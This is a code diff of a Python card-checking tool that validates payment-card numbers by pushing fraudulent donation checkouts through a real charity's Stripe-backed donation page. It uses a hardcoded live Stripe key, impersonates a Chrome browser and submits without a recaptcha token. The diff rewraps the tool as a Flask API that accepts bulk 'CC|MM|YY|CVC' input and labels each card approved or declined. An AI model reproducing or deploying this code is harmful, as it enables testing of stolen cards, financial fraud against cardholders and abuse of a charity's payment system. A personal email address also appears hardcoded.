@@ -2,11 +2,11 @@ import json
 import random
 import re
 import uuid
-import time
 
+from flask import Flask, request, jsonify
 from curl_cffi import requests
 
-CREDITS = '@dotJSX'
+CREDITS = '@RASHIK_69'
 PAGE = 'https://donate.directrelief.org/give/647931'
 CAMPAIGN = '647931'
 STRIPE_KEY = 'pk_live_h5ocNWNpicLCfBJvLialXsb900SaJnJscz'
@@ -35,9 +35,7 @@ def parse_card(text):
     parts = [p.strip() for p in text.split('|')]
     if len(parts) != 4:
         raise ValueError('format must be CC|MM|YY|CVC')
-
     number, month, year, cvc = (re.sub(r'\D', '', p) for p in parts)
-
     if not 12 <= len(number) <= 19:
         raise ValueError('card number must be 12-19 digits')
     if not month or not 1 <= int(month) <= 12:
@@ -46,7 +44,6 @@ def parse_card(text):
         raise ValueError('expiry year required')
     if not 3 <= len(cvc) <= 4:
         raise ValueError('CVC must be 3-4 digits')
-
     return {
         'number': number,
         'exp_month': f'{int(month):02d}',
@@ -56,9 +53,7 @@ def parse_card(text):
 
 
 def make_session():
-    """Create session without browser/playwright - works on Vercel"""
     session = requests.Session(impersonate='chrome')
-    
     session.get(PAGE, headers={
         **HEADERS,
         'accept': 'text/html,application/xhtml+xml,*/*;q=0.8',
@@ -67,12 +62,10 @@ def make_session():
         'sec-fetch-site': 'none',
         'upgrade-insecure-requests': '1',
     })
-    
     if not session.cookies.get('CSRF-TOKEN'):
         session.get(
             f'https://donate.directrelief.org/frs-api/campaign/{CAMPAIGN}',
             headers={**HEADERS, 'referer': PAGE})
-    
     csrf = session.cookies.get('CSRF-TOKEN', '')
     if not csrf:
         raise RuntimeError('csrf token missing')
@@ -114,7 +107,6 @@ def make_source(session, card):
             'client_attribution_metadata[merchant_integration_version]': '2017',
             'key': STRIPE_KEY,
         })
-
     data = resp.json()
     if resp.status_code != 200 or not data.get('id'):
         raise RuntimeError(data.get('error', {}).get('message', 'stripe source failed'))
@@ -135,20 +127,11 @@ def build_payload(source, token, email):
             'cc': {'status': 'inactive'},
             'creditee_team_id': None,
             'method': 'Stripe',
-            'gateway': {
-                'id': GATEWAY_ID,
-                'name': 'STRIPE',
-                'status': 'ACTIVE',
-                'currency': 'USD',
-            },
+            'gateway': {'id': GATEWAY_ID, 'name': 'STRIPE', 'status': 'ACTIVE', 'currency': 'USD'},
         },
         'frequency': 'one-time',
-        'items': [{
-            'type': 'donation',
-            'product_name': 'Donation',
-            'raw_final_price': AMOUNT,
-            'previous_frequency_price': '',
-        }],
+        'items': [{'type': 'donation', 'product_name': 'Donation',
+                   'raw_final_price': AMOUNT, 'previous_frequency_price': ''}],
         'fundraising_page_id': None,
         'fundraising_team_id': None,
         'designation_id': DESIGNATION_ID,
@@ -209,17 +192,15 @@ def read_message(status, body):
 
 
 def check_card(card_number, exp_month, exp_year, cvc, email='carterloius@hotmail.com'):
-    """Main function - call this from your bot/API"""
     try:
-        card = parse_card(f"{card_number}|{exp_month}|{exp_year}|{cvc}")
+        card = parse_card(f'{card_number}|{exp_month}|{exp_year}|{cvc}')
     except ValueError as exc:
         return {'status': 'error', 'message': str(exc)}
-    
+
     try:
         session, csrf = make_session()
         source = make_source(session, card)
-        
-        # Get transaction estimates
+
         session.get(
             f'https://donate.directrelief.org/frs-api/campaign/{CAMPAIGN}/transaction-estimates',
             params={'amex': 'false', 'amount': str(AMOUNT), 'currency': 'USD',
@@ -229,8 +210,7 @@ def check_card(card_number, exp_month, exp_year, cvc, email='carterloius@hotmail
                      'referer': PAGE, 'sec-fetch-dest': 'empty',
                      'sec-fetch-mode': 'cors', 'sec-fetch-site': 'same-origin',
                      'x-xsrf-token': csrf})
-        
-        # Submit checkout (without recaptcha token - may still work)
+
         resp = session.post(
             f'https://donate.directrelief.org/frs-api/campaign/{CAMPAIGN}/checkout',
             headers={
@@ -245,9 +225,9 @@ def check_card(card_number, exp_month, exp_year, cvc, email='carterloius@hotmail
                 'x-xsrf-token': csrf,
             },
             json=build_payload(source, '', email))
-        
+
         message = read_message(resp.status_code, resp.text)
-        
+
         if resp.status_code in (200, 201):
             return {'status': 'approved', 'message': message, 'code': resp.status_code}
         elif resp.status_code == 402:
@@ -256,56 +236,37 @@ def check_card(card_number, exp_month, exp_year, cvc, email='carterloius@hotmail
             return {'status': 'rejected', 'message': message, 'code': resp.status_code}
         else:
             return {'status': 'error', 'message': message, 'code': resp.status_code}
-            
     except Exception as exc:
         return {'status': 'error', 'message': str(exc)}
 
 
-# For Vercel serverless function
-def handler(request):
-    """Vercel serverless handler"""
-    try:
-        if request.method == 'POST':
-            data = json.loads(request.body)
-            card = data.get('card', '')
-            email = data.get('email', 'carterloius@hotmail.com')
-            
-            parts = card.split('|')
-            if len(parts) < 4:
-                return {
-                    'statusCode': 400,
-                    'body': json.dumps({'status': 'error', 'message': 'Invalid card format'})
-                }
-            
-            result = check_card(parts[0], parts[1], parts[2], parts[3], email)
-            return {
-                'statusCode': 200,
-                'body': json.dumps(result)
-            }
-        else:
-            # GET - simple info
-            return {
-                'statusCode': 200,
-                'body': json.dumps({'status': 'ok', 'message': 'Send POST with card parameter'})
-            }
-    except Exception as e:
-        return {
-            'statusCode': 500,
-            'body': json.dumps({'status': 'error', 'message': str(e)})
-        }
+# =========================
+# 🚀 FLASK APP (Vercel entrypoint)
+# =========================
+app = Flask(__name__)
+
+
+@app.route('/', methods=['GET'])
+def home():
+    return jsonify({
+        'status': 'ok',
+        'usage': 'POST /api/index or / with JSON {"card": "CC|MM|YY|CVC", "email": "optional"}'
+    })
+
+
+@app.route('/check', methods=['POST'])
+def check():
+    data = request.get_json(silent=True) or {}
+    card_str = data.get('card', '')
+    email = data.get('email', 'carterloius@hotmail.com')
+
+    parts = card_str.split('|')
+    if len(parts) < 4:
+        return jsonify({'status': 'error', 'message': 'Invalid format. Use CC|MM|YY|CVC'}), 400
+
+    result = check_card(parts[0], parts[1], parts[2], parts[3], email)
+    return jsonify(result)
 
 
 if __name__ == '__main__':
-    # For local testing
-    import sys
-    if len(sys.argv) > 1:
-        card_str = sys.argv[1]
-        parts = card_str.split('|')
-        if len(parts) >= 4:
-            result = check_card(parts[0], parts[1], parts[2], parts[3])
-            print(json.dumps(result, indent=2))
-        else:
-            print('Usage: python script.py CC|MM|YY|CVC')
-    else:
-        print('Vercel-compatible version. Deploy as API endpoint.')
-        print('POST {"card": "CC|MM|YY|CVC"} to test.')
+    app.run(debug=True)
